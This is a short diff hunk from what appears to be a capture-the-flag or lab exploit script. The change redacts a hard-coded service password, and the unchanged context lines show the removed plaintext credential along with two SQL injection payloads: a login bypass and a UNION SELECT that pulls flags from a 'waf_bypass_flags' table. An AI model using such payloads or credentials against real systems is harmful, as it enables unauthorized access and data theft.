@@ -33,7 +33,7 @@ urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 DEFAULT_TARGET = "https://<target-ip>"
 DEFAULT_FLEET = "http://10.10.10.2:8080"
 FLEET_USER = "svc_waf"
-FLEET_PASS = "Nx_W@F_Acc3ss!_8832"
+FLEET_PASS = "<redacted>"
 SQLI_LOGIN = "' OR 1=1 -- -"
 F2_SQL = "' UNION SELECT id, flag, note, 0, '', '' FROM waf_bypass_flags -- "
 
